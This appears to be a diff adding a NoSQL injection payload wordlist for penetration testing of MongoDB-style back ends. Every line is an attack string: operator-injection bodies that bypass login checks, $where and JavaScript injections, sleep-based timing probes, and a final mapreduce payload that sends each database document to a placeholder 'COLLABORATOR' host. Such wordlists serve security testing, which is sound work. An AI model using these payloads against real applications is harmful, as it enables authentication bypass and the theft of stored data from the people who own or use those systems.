@@ -1,0 +1,59 @@
+# NoSQL Injection Test Payloads
+# Covers: MongoDB, CouchDB, JSON injection, operator injection, authentication bypass
+true, $where: '1 == 1'
+, $where: '1 == 1'
+$where: '1 == 1'
+', $where: '1 == 1
+1, $where: '1 == 1'
+{ $where: '1 == 1' }
+{ "$where": "1 == 1" }
+';return true;var a='
+";return true;var a="
+';return(true);var a='
+{ $gt: "" }
+{ "$gt": "" }
+{ $ne: "" }
+{ "$ne": "" }
+{ $ne: null }
+{ "$ne": null }
+{ $gt: undefined }
+{ "$gt": undefined }
+{ $exists: true }
+{ "$exists": true }
+{ $nin: [] }
+{ "$nin": [] }
+{ $regex: ".*" }
+{ "$regex": ".*" }
+{ $regex: "^admin" }
+{ "$regex": "^admin" }
+{ $regex: "^a", $nin: [] }
+[$ne]=1
+[$gt]=
+[$exists]=true
+[$regex]=.*
+[$nin][]=
+[$ne]=null
+username[$ne]=invalid&password[$ne]=invalid
+username[$gt]=&password[$gt]=
+username[$exists]=true&password[$exists]=true
+username[$regex]=.*&password[$regex]=.*
+username[$regex]=^adm&password[$ne]=
+{"username":{"$ne":""},"password":{"$ne":""}}
+{"username":{"$gt":""},"password":{"$gt":""}}
+{"username":{"$regex":".*"},"password":{"$regex":".*"}}
+{"username":{"$regex":"^admin"},"password":{"$ne":""}}
+{"$or":[{"username":"admin"},{"username":"administrator"}]}
+{"username":"admin","password":{"$gt":""}}
+{"username":{"$in":["admin","administrator","root"]},"password":{"$ne":""}}
+' || 1==1//
+' || 1==1%00
+admin' || '1'=='1
+admin' || ''=='
+{"username": {"$gt": ""}, "password": {"$gt": ""}}
+';sleep(5000);'
+';sleep(5000);var a='
+{"$where":"sleep(5000)"}
+{"$where":"function(){sleep(5000)}"}
+1;sleep(5000)
+1';sleep(5000);'
+{"mapreduce":"x]},function(emit){emit(1,1)}},function(a,b){return 1},{ out:\"x\"});db.x.find().forEach(function(d){var x = tojson(d);var curl = new XMLHttpRequest();curl.open('GET','http://COLLABORATOR/?d='+x);curl.send()});//"}
